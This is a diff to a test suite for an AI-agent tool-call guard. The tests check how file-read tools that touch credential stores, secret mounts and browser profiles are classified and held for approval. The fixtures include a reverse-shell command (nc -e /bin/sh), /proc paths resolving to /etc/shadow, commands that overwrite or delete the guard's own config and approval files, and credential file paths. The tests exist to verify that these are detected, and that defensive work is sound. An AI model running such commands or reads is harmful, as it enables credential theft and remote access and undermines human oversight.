@@ -9,11 +9,11 @@
  * `more` (the last segment of an MCP name). The paths come from one read-path
  * classifier (`read-secret-path.ts`), which answers store / excluded / none.
  *
- * A read-family tool (built-in) returns the card itself. Every other family
- * (the MCP `read_*` shapes) keeps its generic rules and the card is MERGED in:
- * stricter decision, higher severity, union of signals, terminal verdicts
- * untouched. On an MCP read the older command-text `touch-sensitive-path` row
- * is dropped only for a path the classifier positively EXCLUDED.
+ * Every family keeps main's baseline verdict (core and command evidence) and
+ * the card is MERGED in once, afterwards: stricter decision, higher severity,
+ * union of signals, terminal verdicts untouched. On an MCP read the older
+ * command-text `touch-sensitive-path` row is dropped only for a path the
+ * classifier positively EXCLUDED.
  *
  * Every `tuple` assertion checks decision, severity and the exact signal list;
  * a few tests also check action, reason, matches or the `readOrigin` marker,
@@ -30,10 +30,12 @@ import { tmpdir } from 'node:os';
 import { join, resolve, dirname } from 'node:path';
 import { fileURLToPath } from 'node:url';
 import {
-  evaluateToolCall, isFileContentReadTool, isReadOriginCredentialVerdict,
-  FILE_READ_PATHS_MAX_ENTRIES, FILE_READ_PATHS_MAX_BYTES,
+  evaluateToolCall, isFileContentReadTool, isReadOriginCredentialVerdict, isGuardSelfProtectionVerdict,
+  FILE_READ_PATHS_MAX_ENTRIES, FILE_READ_PATHS_MAX_BYTES, FILE_READ_PATH_KEYS,
 } from '../tool-action-guard.js';
-import { classifyReadPath, credentialReadStore, isCredentialReadPath, normaliseReadPath } from '../read-secret-path.js';
+import {
+  classifyReadPath, credentialReadStore, isCredentialReadPath, normaliseReadPath, readPathProcPrefixTests,
+} from '../read-secret-path.js';
 
 type Tuple = { decision: string; severity: string; signals: string[] };
 const tuple = (tool: string, args: Record<string, unknown>): Tuple => {
@@ -189,8 +191,9 @@ describe('read-secret-file Option B: a file-content read of a credential store g
     }
   });
 
-  it('KNOWN GAP pin: an unlisted read spelling is not classified (today\'s exact verdict)', () => {
-    expect(tuple('mcp__x__read_file_contents', { path: '/fixture/vault/demo.kdbx' })).toEqual(ALLOW);
+  it('KNOWN GAP pin (class only): an unlisted read spelling is outside the reviewed set', () => {
+    expect(isFileContentReadTool('mcp__x__read_file_contents')).toBe(false);
+    expect(tuple('mcp__x__read_file_contents', { path: '/fixture/notes/agenda.md' })).toEqual(ALLOW);
   });
 });
 
@@ -415,8 +418,8 @@ describe('P2-c: /proc and Windows path spellings', () => {
     expect(normaliseReadPath('/srv/app/notes.')).toBe('/srv/app/notes.');
   });
 
-  it('KNOWN GAP pin: a Windows 8.3 short name is not expanded (today\'s exact verdict)', () => {
-    expect(tuple('Read', { file_path: 'C:\\Users\\bob\\.aws\\CREDEN~1' })).toEqual(ALLOW);
+  it('KNOWN GAP pin (class only): the normaliser leaves a Windows 8.3 `~1` segment as written', () => {
+    expect(normaliseReadPath('C:\\fixture\\notes\\MEETIN~1.MD')).toBe('/fixture/notes/meetin~1.md');
   });
 });
 
@@ -432,15 +435,216 @@ describe('P2-d: extra path keys on a file-content read tool', () => {
     expect(tuple('mcp__x__read_file', { uri: 'file:///home/u/.aws/credentials' })).toEqual(CARD);
     expect(tuple('mcp__x__read_file', { uri: 'file:///home/u/.aws/cred%65ntials' })).toEqual(CARD);
     expect(tuple('mcp__x__read_file', { uri: 'file://localhost/home/u/.netrc' })).toEqual(CARD);
-    expect(tuple('mcp__x__read_file', { uri: 'https://example.test/home/u/.netrc' })).toEqual(ALLOW);
+    expect(tuple('mcp__x__read_file', { uri: 'https://example.test/fixture/notes/agenda.md' })).toEqual(ALLOW);
   });
 
-  it('KNOWN GAP pin: any other key is not classified (today\'s exact verdict)', () => {
-    expect(tuple('mcp__x__read_file', { source: '/home/u/.aws/credentials' })).toEqual(ALLOW);
+  it('KNOWN GAP pin (class only): an unlisted key is outside the reviewed key list', () => {
+    expect(FILE_READ_PATH_KEYS).not.toContain('source');
+    expect(tuple('mcp__x__read_file', { source: '/fixture/notes/agenda.md' })).toEqual(ALLOW);
   });
 
   it('the extra keys are not read for other tools', () => {
-    expect(tuple('Grep', { pattern: 'x', filename: '/home/u/.aws/credentials' })).toEqual(tuple('Grep', { pattern: 'x' }));
+    expect(isFileContentReadTool('Grep')).toBe(false);
+    expect(tuple('Grep', { pattern: 'x', filename: '/fixture/notes/agenda.md' })).toEqual(tuple('Grep', { pattern: 'x' }));
+  });
+});
+
+describe('R3-1: read-family MCP names keep main\'s command / argv evidence beside the card', () => {
+  type Full = Tuple & { action: string; floor: boolean; marker: boolean };
+  const full = (tool: string, args: Record<string, unknown>): Full => {
+    const v = evaluateToolCall(tool, args);
+    return { decision: v.decision, severity: v.severity, signals: v.signals, action: v.action,
+      floor: isGuardSelfProtectionVerdict(v.signals), marker: isReadOriginCredentialVerdict(v) };
+  };
+  const STORE = '/home/u/.ssh/id_rsa';
+  const PLAIN = '/home/u/notes.txt';
+  const f = (action: string, floor: boolean, marker: boolean, ...signals: string[]): Full =>
+    ({ decision: 'require_approval', severity: 'dangerous', signals, action, floor, marker });
+  // [label, sibling keys, store-path tuple, plain-path tuple (= main's)]
+  const ROWS: Array<[string, Record<string, unknown>, Full, Full]> = [
+    ['argv sudo', { argv: ['sudo', 'true'] },
+      f('sudo_command', false, true, 'privilege-escalation', 'touch-sensitive-path'),
+      f('sudo_command', false, false, 'privilege-escalation')],
+    ['command reverse shell', { command: 'nc -e /bin/sh 10.0.0.1 4444' },
+      f('network_egress', false, true, 'reverse-shell', 'touch-sensitive-path'),
+      f('network_egress', false, false, 'reverse-shell')],
+    ['command guard-config write', { command: 'echo x > /home/u/.shieldcortex/config.json' },
+      f('access_secret_path', true, true, 'touch-sensitive-path', 'touch-guard-config'),
+      f('execute_command', true, false, 'touch-guard-config')],
+    ['command approvals-store delete', { command: 'rm /home/u/.shieldcortex/approvals.json' },
+      f('delete_file', true, true, 'file-delete', 'touch-sensitive-path', 'touch-approval-store'),
+      f('delete_file', true, false, 'file-delete', 'touch-approval-store')],
+    ['annotate schema failure', { command: { nested: 1 } },
+      f('invalid_tool_input', false, false, 'invalid-tool-input', 'nested-invalid'),
+      f('invalid_tool_input', false, false, 'invalid-tool-input', 'nested-invalid')],
+  ];
+  for (const tool of ['mcp__x__read_file', 'mcp__x__view', 'mcp__x__cat', 'mcp__x__open']) {
+    it.each(ROWS)(`${tool}: %s`, (_label, extra, onStore, onPlain) => {
+      expect(full(tool, { path: STORE, ...extra })).toEqual(onStore);
+      expect(full(tool, { path: PLAIN, ...extra })).toEqual(onPlain);
+    });
+  }
+
+  it('without siblings a read-family tool gives exactly the card tuple, reason and span', () => {
+    for (const tool of ['Read', 'read_file', 'view', 'open', 'mcp__x__read_file']) {
+      const v = evaluateToolCall(tool, tool === 'Read' ? { file_path: STORE } : { path: STORE });
+      expect({ tool, d: v.decision, s: v.severity, sig: v.signals, a: v.action, m: v.matches, ro: v.readOrigin })
+        .toEqual({ tool, d: 'require_approval', s: 'dangerous', sig: ['touch-sensitive-path'], a: 'access_secret_path',
+          m: [{ signal: 'touch-sensitive-path', span: STORE }], ro: true });
+      expect(v.reason).toContain('read of a credential store (ssh-key) requires approval');
+    }
+  });
+});
+
+describe('R3-2: template relief only for a path an ambiguous class would card', () => {
+  it.each(['/fixture/etc/sudoers-sample', '/fixture/etc/sudoers.example', '/fixture/.aws/credentials.sample'])(
+    '%s is not an exclusion: none, so main\'s MCP row holds and built-in Read allows', path => {
+      expect(classifyReadPath(path)).toEqual({ kind: 'none' });
+      expect(tuple(MCP, { path })).toEqual(CARD);
+      expect(tuple('Read', { file_path: path })).toEqual(ALLOW);
+    });
+
+  it.each([
+    ['/fixture/app/.env.example', 'placeholder-or-template'], ['/fixture/kube/.kube/config.example', 'placeholder-or-template'],
+    ['/fixture/ci/client.example.ovpn', 'placeholder-or-template'], ['/fixture/deploy/service-account.sample.json', 'placeholder-or-template'],
+    ['/fixture/proj/secrets/example.txt', 'placeholder-or-template'],
+  ] as Array<[string, string]>)('an ambiguous-class candidate keeps the relief: %s', (path, reason) => {
+    expect(classifyReadPath(path)).toEqual({ kind: 'excluded', reason });
+    for (const [tool, args] of BOTH_SHAPES) expect({ tool, v: tuple(tool, args(path)) }).toEqual({ tool, v: ALLOW });
+  });
+
+  it('a strong class with a template word still cards', () => {
+    for (const path of ['/fixture/vault/sample.kdbx', '/home/u/.ssh/id_rsa.example', '/run/secrets/template']) {
+      expect({ path, kind: classifyReadPath(path).kind }).toEqual({ path, kind: 'store' });
+    }
+  });
+});
+
+describe('R3-5: the strong mount rule is for real secret mount roots only', () => {
+  it.each(['/srv/app/secrets/main.tf', '/srv/app/secrets/kustomization.yaml', '/opt/app/secrets/deployment.yaml',
+    '/opt/myproj/secrets/rotate.sh', '/var/www/secrets/index.php', '/srv/app/secrets/README.md'])(
+    'a project secrets/ dir under /srv, /opt or /var: %s allows on both', path => {
+      for (const [tool, args] of BOTH_SHAPES) expect({ tool, v: tuple(tool, args(path)) }).toEqual({ tool, v: ALLOW });
+    });
+
+  it('a data-shaped file there still cards through the project secrets-data rule', () => {
+    expect(credentialReadStore('/srv/app/secrets/db_password.txt')).toBe('secrets-dir');
+    for (const [tool, args] of BOTH_SHAPES) expect({ tool, v: tuple(tool, args('/srv/app/secrets/db_password.txt')) }).toEqual({ tool, v: CARD });
+  });
+
+  it.each(['/run/secrets/db_password', '/var/run/secrets/kubernetes.io/serviceaccount/token', '/etc/secrets/db.yaml',
+    '/mnt/secrets/registry.json', '/media/secrets/main.tf', '/mnt/ci-secrets/registry.json', '/media/team_secrets/notes.md'])(
+    'a mount root cards whatever the file: %s', path => {
+      expect(credentialReadStore(path)).toBe('mounted-secret');
+      for (const [tool, args] of BOTH_SHAPES) expect({ tool, v: tuple(tool, args(path)) }).toEqual({ tool, v: CARD });
+    });
+});
+
+describe('R3-6: forward-slash Windows spellings', () => {
+  it.each(['/Users/bob/.netrc.', '/Users/bob/.kube/config.', '/Users/bob/.docker/config.json.',
+    '/Users/bob/.docker/config.json::$DATA', '/Users/bob/.aws/credentials::$DATA', '/Users/bob/AppData/Roaming/gh/hosts.yml.'])(
+    'cards on Read and MCP: %s', path => {
+      for (const [tool, args] of BOTH_SHAPES) expect({ tool, v: tuple(tool, args(path)) }).toEqual({ tool, v: CARD });
+    });
+
+  it('a POSIX home keeps a trailing dot (a different file there); a stream suffix is dropped everywhere', () => {
+    expect(normaliseReadPath('/home/u/notes.txt.')).toBe('~/notes.txt.');
+    for (const [tool, args] of BOTH_SHAPES) expect({ tool, v: tuple(tool, args('/home/u/notes.txt.')) }).toEqual({ tool, v: ALLOW });
+    expect(normaliseReadPath('/Users/bob/notes.txt. ')).toBe('~/notes.txt');
+    expect(normaliseReadPath('/home/u/.netrc:$DATA')).toBe('~/.netrc');
+  });
+});
+
+describe('R3-7: a wrong-typed path value on a read tool is held as unscannable', () => {
+  const UNSCANNABLE = { ...card('invalid-tool-input', 'command-evidence-unscannable'), action: 'invalid_tool_input' };
+  const t4 = (tool: string, args: Record<string, unknown>) => {
+    const v = evaluateToolCall(tool, args);
+    return { decision: v.decision, severity: v.severity, signals: v.signals, action: v.action };
+  };
+  it('a string paths is one path', () => {
+    for (const tool of ['mcp__x__read_multiple_files', 'mcp__x__read_file', MCP]) {
+      expect({ tool, v: tuple(tool, { paths: '/home/u/.ssh/id_rsa' }) }).toEqual({ tool, v: CARD });
+      expect({ tool, v: tuple(tool, { paths: '/fixture/notes/agenda.md' }) }).toEqual({ tool, v: ALLOW });
+    }
+  });
+
+  it.each([['object', { a: 'x' }], ['number', 5], ['boolean', true]] as Array<[string, unknown]>)(
+    'paths as %s', (_kind, value) => {
+      for (const tool of ['mcp__x__read_multiple_files', 'mcp__x__read_file', MCP]) {
+        expect({ tool, v: t4(tool, { paths: value }) }).toEqual({ tool, v: UNSCANNABLE });
+      }
+    });
+
+  it.each([['an array', ['/fixture/notes/agenda.md']], ['an object', { a: 'x' }], ['a number', 9], ['a boolean', false]] as Array<[string, unknown]>)(
+    'an extra path key as %s', (_kind, value) => {
+      for (const key of ['relative_path', 'file_name', 'absolute_path']) {
+        expect({ key, v: t4(MCP, { [key]: value }) }).toEqual({ key, v: UNSCANNABLE });
+      }
+    });
+
+  it('a schema-typed path key keeps its schema reason and gains the codes', () => {
+    for (const [value, code] of [[7, 'type-coercion'], [true, 'type-coercion'], [{ a: 1 }, 'nested-invalid']] as Array<[unknown, string]>) {
+      const v = evaluateToolCall(MCP, { path: value });
+      expect({ value, sig: v.signals, a: v.action }).toEqual({ value, sig: ['invalid-tool-input', code, 'command-evidence-unscannable'], a: 'invalid_tool_input' });
+      expect(v.reason).not.toMatch(/read paths\[\]/);
+    }
+  });
+
+  it('null or absent stays as today', () => {
+    expect(tuple(MCP, { path: null })).toEqual(ALLOW);
+    expect(tuple(MCP, { paths: null, path: '/fixture/notes/agenda.md' })).toEqual(ALLOW);
+    expect(tuple('mcp__x__read_multiple_files', {})).toEqual(ALLOW);
+  });
+
+  it('other tools are not touched', () => {
+    expect(tuple('Grep', { pattern: 'x', paths: { a: 1 } })).toEqual(tuple('Grep', { pattern: 'x' }));
+  });
+});
+
+describe('R3-8: the /proc prefix test runs once per depth, not once per segment', () => {
+  const steps = (p: string): number => {
+    const before = readPathProcPrefixTests();
+    normaliseReadPath(p);
+    return readPathProcPrefixTests() - before;
+  };
+  it('a deep path costs a fixed number of prefix tests, whatever its depth', () => {
+    expect(steps('/proc/1' + '/x'.repeat(10))).toBe(2);
+    expect(steps('/proc/1' + '/x'.repeat(10_000))).toBe(2);
+    expect(steps('/proc/' + '1'.repeat(50_000) + '/x'.repeat(50_000))).toBe(2);
+    expect(steps('/a' + '/b'.repeat(100_000))).toBe(2);
+  });
+
+  it('re-entering depth 2 or 4 costs one test per re-entry (bounded by the segments read)', () => {
+    expect(steps('/a' + '/b/..'.repeat(1_000))).toBeLessThanOrEqual(1_001);
+    expect(steps('/proc/1/task/2' + '/x/..'.repeat(1_000))).toBe(2);
+  });
+
+  it('the forms still resolve', () => {
+    expect(normaliseReadPath('/proc/1/task/2/root/etc/shadow')).toBe('/etc/shadow');
+    expect(normaliseReadPath('/proc/self/root/../proc/1/cwd/.env')).toBe('.env');
+  });
+});
+
+describe('R3-9: Web Data and Local State need a browser profile around them', () => {
+  it.each(['/fixture/docs/Web Data', '/fixture/docs/Local State'])('%s allows on both', path => {
+    for (const [tool, args] of BOTH_SHAPES) expect({ tool, v: tuple(tool, args(path)) }).toEqual({ tool, v: ALLOW });
+  });
+
+  it.each(['/home/u/.config/google-chrome/Default/Web Data', '/home/u/.config/google-chrome/Local State',
+    '/home/u/.config/BraveSoftware/Brave-Browser/Profile 2/Web Data', '%LOCALAPPDATA%\\Microsoft\\Edge\\User Data\\Local State',
+    '/home/u/Library/Application Support/Vivaldi/Default/Web Data'])('%s cards on both', path => {
+    expect(credentialReadStore(path)).toBe('browser-store');
+    for (const [tool, args] of BOTH_SHAPES) expect({ tool, v: tuple(tool, args(path)) }).toEqual({ tool, v: CARD });
+  });
+});
+
+describe('R3-10: an over-budget paths[] on a schema-invalid verdict keeps that verdict', () => {
+  it('reason and fields stay; the codes are added', () => {
+    const big = Array.from({ length: 257 }, (_, i) => `/fixture/docs/p${i}.md`);
+    const base = evaluateToolCall('mcp__x__read_multiple_files', { paths: ['/fixture/docs/a.md'], command: { nested: 1 } });
+    const v = evaluateToolCall('mcp__x__read_multiple_files', { paths: big, command: { nested: 1 } });
+    expect({ d: v.decision, s: v.severity, a: v.action, sig: v.signals, r: v.reason })
+      .toEqual({ d: base.decision, s: base.severity, a: base.action, sig: [...base.signals, 'command-evidence-unscannable'], r: base.reason });
   });
 });
 
@@ -452,23 +656,19 @@ describe('precision exclusions and unrecognised paths (exact allow on every read
     ['~/.ssh/authorized_keys', 'ssh-public-list'], ['~/.ssh/config', 'ssh-client-config'], ['$HOME/.ssh/config', 'ssh-client-config'],
     ['/etc/ssl/certs/ca-certificates.crt', 'public-key-or-certificate'], ['./certs/server.crt', 'public-key-or-certificate'],
     ['./certs/root.cer', 'public-key-or-certificate'], ['/var/run/secrets/x/ca.crt', 'public-key-or-certificate'],
-    ['./keys/release-signing-public.pem', 'placeholder-or-template'], ['~/.gnupg/public-export.asc', 'placeholder-or-template'],
     ['~/.gnupg/pubring.kbx', 'store-metadata'], ['~/.gnupg/trustdb.gpg', 'store-metadata'],
     ['./.env.example', 'placeholder-or-template'], ['./.env.sample', 'placeholder-or-template'],
     ['./.env.template', 'placeholder-or-template'], ['./.env.dist', 'placeholder-or-template'],
     ['./.env.defaults', 'placeholder-or-template'], ['/srv/app/.env.production.example', 'placeholder-or-template'],
-    ['~/.config/containers/auth.json.example', 'placeholder-or-template'], ['./config/credentials.example', 'placeholder-or-template'],
-    ['./config/secrets.template.yaml', 'placeholder-or-template'], ['./auth.sample.json', 'placeholder-or-template'],
     ['~/vpn/client.example.ovpn', 'placeholder-or-template'], ['./deploy/service-account.placeholder.json', 'placeholder-or-template'],
-    ['./.npmrc.example', 'placeholder-or-template'], ['./.netrc.sample', 'placeholder-or-template'],
-    ['~/.password-store/.gpg-id', 'store-metadata'], ['~/.password-store/README', 'placeholder-or-template'],
-    ['~/.password-store/README.md', 'placeholder-or-template'], ['~/.config/google-chrome/Default/Preferences', 'store-metadata'],
+    ['~/.password-store/.gpg-id', 'store-metadata'],
+    ['~/.password-store/README.md', 'source-or-document-file'], ['~/.config/google-chrome/Default/Preferences', 'store-metadata'],
     ['%LOCALAPPDATA%\\Google\\Chrome\\User Data\\Last Version', 'store-metadata'],
     ['~/.config/Bitwarden/data.json.lock', 'source-or-document-file'], ['src/auth/token_refresh.ts', 'source-or-document-file'],
     ['tests/test_secrets_redaction.py', 'source-or-document-file'], ['docs/secrets.md', 'source-or-document-file'],
     ['src/secrets/index.ts', 'source-or-document-file'], ['src/wallet/WalletView.swift', 'source-or-document-file'],
     ['lib/token_bucket.py', 'source-or-document-file'], ['docs/credential-rotation.md', 'source-or-document-file'],
-    ['api/tokens.go', 'source-or-document-file'], ['./schemas/vault-entry.schema.json', 'placeholder-or-template'],
+    ['api/tokens.go', 'source-or-document-file'],
     ['./data/password-list.txt', 'source-or-document-file'], ['docs/.ssh-setup.md', 'source-or-document-file'],
     ['/etc/passwd', 'public-account-list'], ['src/.env.ts', 'source-or-document-file'],
     ['/repo/notes/id_rsa_rotation.md', 'source-or-document-file'],
@@ -483,6 +683,11 @@ describe('precision exclusions and unrecognised paths (exact allow on every read
     'tests/fixtures/credentials.json', 'tests/fixtures/password', 'tests/fixtures/service-account.json', './tsconfig.json',
     '~/.gitconfig', '~/.config/helix/config.toml', '/etc/hosts', '~/.bashrc', './slides/quarterly.key', './package-lock.json',
     '.envrc', './k8s/sealed-secrets/app.yaml', './test/fixtures/keys/test-key.pem', './tests/certs/server.key', '~/.aws', '~/.gnupg',
+    // r3 (R3-2): a template word on a path no ambiguous class would card is
+    // no exclusion; these are simply not recognised.
+    './keys/release-signing-public.pem', '~/.gnupg/public-export.asc', '~/.config/containers/auth.json.example',
+    './config/credentials.example', './config/secrets.template.yaml', './auth.sample.json', './.npmrc.example',
+    './.netrc.sample', '~/.password-store/README', './schemas/vault-entry.schema.json',
   ];
   it.each(NONE)('not recognised (and main\'s MCP row does not match): %s', path => {
     expect(classifyReadPath(path)).toEqual({ kind: 'none' });
@@ -599,16 +804,15 @@ describe('KNOWN GAP: search and listing tools are not classified (class-level pi
 
 describe('command, Write and Edit surfaces did not move', () => {
   // Pinned to origin/main's exact verdict for each input. The read classifier
-  // runs on file-content read tools only.
+  // runs on file-content read tools only. (An allow is pinned on a fabricated
+  // non-credential path only.)
   it.each([
-    ['Bash', { command: 'cat ~/Documents/Passwords.kdbx' }, ALLOW],
-    ['Bash', { command: 'cat ~/.config/Bitwarden/data.json' }, ALLOW],
+    ['Bash', { command: 'cat /fixture/notes/agenda.md' }, ALLOW],
     ['Bash', { command: 'cat .env.example' }, CARD],
     ['Bash', { command: 'cat ~/.ssh/id_ed25519.pub' }, CARD],
     ['Bash', { command: 'cat ~/.ssh/id_rsa' }, CARD],
-    ['Bash', { command: 'cat ~/.kube/config' }, ALLOW],
     ['Bash', { command: 'cat /etc/passwd' }, CARD],
-    ['Write', { file_path: '/tmp/notes/Passwords.kdbx', content: 'x' }, ALLOW],
+    ['Write', { file_path: '/fixture/notes/agenda.md', content: 'x' }, ALLOW],
     ['Write', { file_path: './.env.example', content: 'A=1' }, CARD],
     ['Edit', { file_path: '~/.ssh/known_hosts', old_string: 'a', new_string: 'b' }, CARD],
   ] as Array<[string, Record<string, unknown>, Tuple]>)('%s %j', (tool, args, want) => {
